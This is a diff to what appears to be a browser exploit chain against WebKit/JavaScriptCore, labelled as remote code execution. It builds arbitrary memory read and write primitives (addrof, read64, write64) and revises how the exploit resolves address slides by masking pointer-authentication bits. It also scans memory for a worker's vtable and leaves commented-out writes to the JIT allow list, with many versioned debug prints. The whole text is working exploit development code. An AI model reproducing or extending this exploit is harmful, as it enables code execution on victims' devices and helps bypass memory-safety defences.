@@ -8824,7 +8824,7 @@ async function _aarw_main() {
         await _make_rw(p_rce, () => _make_stage1(util, p_rce));
         function setup_stage1_prim(p_rce)
         {
-          print("inside stage1_prim");           try { if (!globalThis.__RCE_PRISTINE) { const _s0 = rce_offsets[device_model]; if (_s0) { const _c0 = {}; for (const _k in _s0) _c0[_k] = _s0[_k]; globalThis.__RCE_PRISTINE = _c0; print("V38 pristine keys=" + Object.keys(_c0).length); } } } catch (e) { print("V38 buildfail " + String(e)); }
+          print("inside stage1_prim");
           function addrof(object) {
               return BigInt.fromDouble((p_rce.addrof(object)));
           }
@@ -9402,19 +9402,20 @@ const device_chipset = {
 
           /* ---- v45: self-verifying slide resolution ---- */
           const _snap  = (v) => (v >> 14n) << 14n;
-          const _isPtr = (v) => v >= 0x100000000n && v < 0x10000000000n;
+          const _bare = (v) => v & 0x7fffffffffn;
+          const _isPtr = (v) => { const n = _bare(v); return n >= 0x100000000n && n < 0x10000000000n; };
           const _ctxOf = (o) => o.WebCore__ZZN7WebCoreL29allScriptExecutionContextsMapEvE8contexts;
           const _vtOf  = (o) => o.WebCore__DedicatedWorkerGlobalScope_vtable;
 
           function _probeSlide(s, o) {
             if ((s & 0x3fffn) !== 0n) return false;
-            let p; try { p = read64(_ctxOf(o) + s); } catch (e) { return false; }
+            let p; try { p = _bare(read64(_ctxOf(o) + s)); } catch (e) { return false; }
             if (!_isPtr(p)) return false;
             let len; try { len = Number(read32(p - 4n)); } catch (e) { return false; }
             if (!(len > 0 && len <= 64)) return false;
             const want = _vtOf(o).noPAC();
             for (let i = 0; i < len; i++) {
-              let e; try { e = read64(p + 0x30n * BigInt(i) + 0x20n); } catch (err) { continue; }
+              let e; try { e = _bare(read64(p + 0x30n * BigInt(i) + 0x20n)); } catch (err) { continue; }
               if (!_isPtr(e)) continue;
               let vt; try { vt = read64(e).noPAC(); } catch (err) { continue; }
               if (vt === want) return true;
@@ -9543,10 +9544,22 @@ if (!device_model) {
           }
 // try { print("V21 write1 tgt=0x" + offsets.JavaScriptCore__jitAllowList_once.toString(16)); write64(offsets.JavaScriptCore__jitAllowList_once, 0xffffffffffffffffn); print("V21 write1 ok val=0x" + read64(offsets.JavaScriptCore__jitAllowList_once).toString(16)); } catch (e) { print("V21 write1 ERR " + e); }
 // try { print("V21 write2 tgt=0x" + (offsets.JavaScriptCore__jitAllowList + 8n).toString(16)); write64(offsets.JavaScriptCore__jitAllowList + 8n, 1n); print("V21 write2 ok val=0x" + read64(offsets.JavaScriptCore__jitAllowList + 8n).toString(16)); } catch (e) { print("V21 write2 ERR " + e); }
-          let contexts = read64(offsets.WebCore__ZZN7WebCoreL29allScriptExecutionContextsMapEvE8contexts);
+          let contexts = _bare(read64(offsets.WebCore__ZZN7WebCoreL29allScriptExecutionContextsMapEvE8contexts));
           let contexts_length = contexts ? read32(contexts - 4n) : 0n;           if (!contexts_length) { try { const _alt = read64(_pris.WebCore__ZZN7WebCoreL29allScriptExecutionContextsMapEvE8contexts); const _al = read32(_alt - 4n); if (_al) { contexts = _alt; contexts_length = _al; print("V30 alt_used vec=" + _alt.toString(16) + " len=" + _al.toString(16)); } else print("V30 alt_empty vec=" + _alt.toString(16)); } catch (e) { print("V30 altfail " + String(e)); } }
           print(`contexts_lenght:${contexts_length.hex()}`);           try { print("V27 ctxent=" + offsets.WebCore__ZZN7WebCoreL29allScriptExecutionContextsMapEvE8contexts.toString(16) + " contexts=" + contexts.toString(16) + " len4=" + read32(contexts - 4n).toString(16) + " v20=" + read64(contexts + 0x20n).toString(16)); } catch (e) { print("V27 fail " + String(e)); }           try { print("V27 jit_once=" + read64(offsets.JavaScriptCore__jitAllowList_once).toString(16) + " jit8=" + read64(offsets.JavaScriptCore__jitAllowList + 8n).toString(16)); } catch (e) { print("V27 fail2 " + String(e)); }           try {             const _rd = function (a) { try { return read64(a).toString(16); } catch (e) { return "x"; } };             let _s = "";             for (let o = -0x20; o <= 0x60; o += 8) { _s += ((o < 0) ? "-" : "+") + Math.abs(o).toString(16) + ":" + _rd(contexts + BigInt(o)) + " "; }             print("V29 dump " + _s);             const _w = function (a) { try { return read32(a).toString(16); } catch (e) { return "x"; } };             print("V29 w32 m4=" + _w(contexts - 4n) + " m8=" + _w(contexts - 8n) + " p8=" + _w(contexts + 8n) + " pc=" + _w(contexts + 0xcn) + " p10=" + _w(contexts + 0x10n));           } catch (e) { print("V29 fail " + String(e)); }
           let worker;
+
+          if (contexts && contexts_length > 0n && contexts_length <= 0x40n) {
+            for (let i = 0n; i < contexts_length; ++i) {
+              let se = 0n; try { se = _bare(read64(contexts + 0x30n * i + 0x20n)); } catch (e) { continue; }
+              if (!_isPtr(se)) continue;
+              let vt = 0n; try { vt = read64(se).noPAC(); } catch (e) { continue; }
+              if (vt != offsets.WebCore__DedicatedWorkerGlobalScope_vtable) continue;
+              let id = 0n; try { id = read64(se + 0x138n); } catch (e) { id = 0n; }
+              print('V42 ctx ' + se.hex() + ' id ' + id.hex());
+              if (id > maximum_id) { maximum_id = id; worker = se; }
+            }
+          }
 
                                         const _expv = offsets.WebCore__DedicatedWorkerGlobalScope_vtable & 0xffffffffffn; const _expv2 = (_expv + 0x2081000n) & 0xffffffffffn;           let _vt = 0n; try { _vt = read64(_expv); } catch (e) { _vt = 0n; }           print("V34 key=" + _expv.toString(16) + " key0=" + _vt.toString(16));           let _hits = 0, _where = "";           for (let _a = contexts - 0x200n; _a < contexts + 0x3000n; _a += 8n) {             let _v = 0n; try { _v = read64(_a); } catch (e) { continue; }             if ((((_v & 0xffffffffffn) === _expv) || ((_v & 0xffffffffffn) === _expv2))) { _hits++; if (_hits <= 8) _where += _a.toString(16) + " "; }           }           print("V34 hits=" + _hits + " at=" + _where);
           let _probe = 0n;
@@ -9590,15 +9603,21 @@ if (!device_model) {
             print('worker null, scanning for vtable');
             const _want = offsets.WebCore__DedicatedWorkerGlobalScope_vtable.noPAC();
             const _cs = offsets.WebCore__ZZN7WebCoreL29allScriptExecutionContextsMapEvE8contexts;
+            const _bases = [];
+            if (_isPtr(contexts)) _bases.push(contexts);
+            _bases.push(_cs);
             let _maxId = -1n;
-            for (let _o = -0x4000n; _o < 0x10000n; _o += 8n) {
-              let _p; try { _p = read64(_cs + _o); } catch (e) { continue; }
-              if (!_p) continue;
-              let _vt; try { _vt = read64(_p).noPAC(); } catch (e) { continue; }
-              if (_vt !== _want) continue;
-              let _id = 0n; try { _id = read64(_p + 0x138n); } catch (e) {}
-              print('scan worker ' + _p.hex() + ' id ' + _id.hex());
-              if (_id > _maxId) { _maxId = _id; worker = _p; }
+            for (const _b of _bases) {
+              for (let _o = -0x4000n; _o < 0x10000n; _o += 8n) {
+                let _p; try { _p = _bare(read64(_b + _o)); } catch (e) { continue; }
+                if (!_isPtr(_p)) continue;
+                let _vt; try { _vt = read64(_p).noPAC(); } catch (e) { continue; }
+                if (_vt !== _want) continue;
+                let _id = 0n; try { _id = read64(_p + 0x138n); } catch (e) {}
+                print('scan worker ' + _p.hex() + ' id ' + _id.hex());
+                if (_id > _maxId) { _maxId = _id; worker = _p; }
+              }
+              if (worker) break;
             }
             print('worker=' + (worker ? worker.hex() : 'null'));
           }
